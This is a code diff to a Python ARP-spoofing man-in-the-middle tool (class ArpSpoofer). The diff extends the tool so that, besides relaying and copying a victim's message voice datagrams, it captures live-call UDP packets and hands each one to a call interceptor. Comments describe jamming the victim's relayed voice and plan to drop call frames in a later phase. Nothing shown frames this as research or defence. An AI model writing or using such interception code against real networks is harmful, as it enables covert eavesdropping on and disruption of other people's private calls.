@@ -28,11 +28,14 @@ class ArpSpoofer:
     REPOISON_SECONDS = 1.5
 
     def __init__(self, sender_ip: str, receiver_ip: str, port: int, on_payload,
-                 log=None, iface: str | None = None, is_blocking=None):
+                 log=None, iface: str | None = None, is_blocking=None,
+                 call_port: int | None = None, on_call_payload=None):
         self.sender_ip = sender_ip
         self.receiver_ip = receiver_ip
         self.port = int(port)
-        self.on_payload = on_payload          # on_payload(data: bytes, src) per captured datagram
+        self.on_payload = on_payload          # on_payload(data: bytes, src) per captured MESSAGE datagram
+        self.call_port = int(call_port) if call_port else None
+        self.on_call_payload = on_call_payload  # on_call_payload(data, src) per captured LIVE-CALL datagram
         self.is_blocking = is_blocking or (lambda: False)   # jam: drop the victim's relayed voice
         self.log = log or (lambda m, level="info": print(f"[ARP] {m}"))
         self.iface = iface
@@ -161,6 +164,17 @@ class ArpSpoofer:
                 self._iq.put_nowait(voice)
             except queue.Full:
                 pass                          # drop the intercept copy, never the relay decision
+        # Live-call frames (UDP call_port) are relayed too (Phase B1 is passive) and a copy is handed
+        # to the call interceptor. Light traffic (~33/s) so a quick hand-off here is fine. Phase B2
+        # will add drop-while-jamming here, mirroring the message voice above.
+        if self.call_port is not None and self.on_call_payload is not None:
+            try:
+                if pkt.haslayer(UDP) and self.call_port in (pkt[UDP].dport, pkt[UDP].sport):
+                    cp = bytes(pkt[UDP].payload)
+                    if cp:
+                        self.on_call_payload(cp, (pkt[IP].src, pkt[UDP].sport))
+            except Exception:
+                pass
 
     def _intercept_loop(self) -> None:
         while self._running:
